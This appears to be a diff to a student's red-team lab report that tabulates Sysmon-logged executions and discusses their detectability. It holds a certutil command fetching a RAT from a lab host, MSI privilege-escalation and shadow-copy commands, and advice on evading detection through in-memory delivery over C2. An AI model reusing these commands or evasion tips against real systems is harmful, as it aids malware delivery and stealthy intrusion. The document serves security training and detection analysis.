@@ -415,7 +415,7 @@ dir C:\temp\sysmon.evtx
 
 1. Create a table listing each significant execution found in the Sysmon logs: Timestamp, Process Name, Parent Process, and Command Line Arguments.
 
-| # | Ctrl+F Keyword | Timestamp | Process Name - og filename | Parent Process - parent image | CMD Line Arguments |
+| # | Ctrl+F Keyword | Timestamp | Process Name | Parent Process | CMD Line Arguments |
 |---|---|---|---|---|---|
 | 1 | rat1 | 6:21:52 AM | msiexec.exe | rat1.exe | msiexec.exe /quiet /package C:\Users\CHAMPU~1\AppData\Local\Temp\phnYIKIdYmi.msi |
 | 2 | certutil | 6:14:25 AM | CertUtil.exe | cmd.exe | certutil -urlcache -f http://10.0.17.25:8000/rat1.exe C:\Users\champuser\Desktop\ratl.exe |
@@ -425,5 +425,7 @@ dir C:\temp\sysmon.evtx
 | 6 | vssadmin | 6:31:40 AM | VSSADMIN.EXE | cmd.exe | C:\Windows\Sysnative\vssadmin.exe list shadows |
 
 2. Provide an analysis of which executions were likely detected by standard security monitoring and which were not.
+* Several of the executions would likely be caught by standard monitoring. Using `certutil` to download the `RAT` in Phase 1 is a well-known technique that almost every detection ruleset flags. In Phase 4, `rat1.exe` launching `msiexec` to run an MSI from the Temp folder matches `AlwaysInstallElevated` signatures, and the `wmic shadow copy` creation and `vssadmin` usage are heavily watched because they are tied to **ransomware**.
 3. Suggest one improvement to the detection logic or one change to your TTPs that would have reduced the likelihood of detection for a specific phase.
+* One change to my Tactics, Techniques, and Procedures would be avoiding the use of certutil to download the RAT over HTTP.  It is one of the most heavily signatured techniques and was most detectable in the whole operation. Instead, I could have delivered the payload in-memory through the existing C2 channel. This leaves nothing for a certutil-download rule to catch and no suspicious binary written to disk.
 
